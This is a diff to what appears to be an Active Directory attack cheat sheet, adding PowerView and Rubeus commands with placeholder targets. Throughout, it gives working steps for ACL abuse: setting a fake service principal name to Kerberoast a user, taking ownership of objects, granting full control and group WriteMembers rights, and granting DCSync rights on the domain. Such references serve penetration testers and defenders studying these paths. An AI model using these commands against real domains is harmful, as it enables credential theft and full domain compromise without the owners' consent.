@@ -41,7 +41,8 @@ impacket-dacledit -action read -target '<TARGET_COMPUTER>$' -dc-ip <DC_IP> '<DOM
 ```
 
 ```powershell
-# PowerView — find interesting ACLs or ACEs for a specific user/SID
+# Check who owns an object & find ACLs assigned to a specific user/SID
+Get-DomainObject -Identity '<TARGET_USER>' | Select-Object objectsid, ntsecuritydescriptor
 Find-InterestingDomainAcl -ResolveGUIDs | Where-Object { $_.IdentityReferenceName -match '<USERNAME>|<GROUP>' }
 Get-DomainObjectAcl -Identity '<TARGET_USER>' -ResolveGUIDs
 Get-DomainObjectAcl -Identity 'DC=<DOMAIN>,DC=<TLD>' -ResolveGUIDs |
@@ -76,7 +77,9 @@ bloodyAD --host <DC_IP> -d '<DOMAIN>' -u '<USERNAME>' -p '<PASSWORD>' \
 ```
 
 ```powershell
-# PowerView & Rubeus equivalent
+# PowerView & Rubeus equivalent (verify WriteSPN right first)
+Get-DomainObjectAcl -Identity '<TARGET_USER>' -ResolveGUIDs |
+    Where-Object { $_.ActiveDirectoryRights -match 'WriteProperty|GenericWrite|GenericAll' -and $_.ObjectAceType -match 'servicePrincipalName' }
 Set-DomainObject -Identity '<TARGET_USER>' -Set @{serviceprincipalname='fake/roast.<DOMAIN>'}
 Rubeus.exe kerberoast /user:<TARGET_USER> /outfile:<KERBEROAST_OUTPUT> /nowrap
 Set-DomainObject -Identity '<TARGET_USER>' -Clear serviceprincipalname
@@ -132,9 +135,10 @@ bloodyAD --host <DC_IP> -d '<DOMAIN>' -u '<USERNAME>' -p '<PASSWORD>' set owner 
 ```
 
 ```powershell
-# PowerView: WriteOwner -> WriteDACL -> GenericAll / DCSync
+# PowerView: WriteOwner -> WriteDACL -> WriteMembers / GenericAll / DCSync
 Set-DomainObjectOwner -Identity '<TARGET_USER>' -OwnerIdentity '<USERNAME>'
 Add-DomainObjectAcl -TargetIdentity '<TARGET_USER>' -PrincipalIdentity '<USERNAME>' -Rights All
+Add-DomainObjectAcl -TargetIdentity '<TARGET_GROUP>' -PrincipalIdentity '<USERNAME>' -Rights WriteMembers
 Add-DomainObjectAcl -TargetIdentity 'DC=<DOMAIN>,DC=<TLD>' -PrincipalIdentity '<USERNAME>' -Rights DCSync
 ```
 
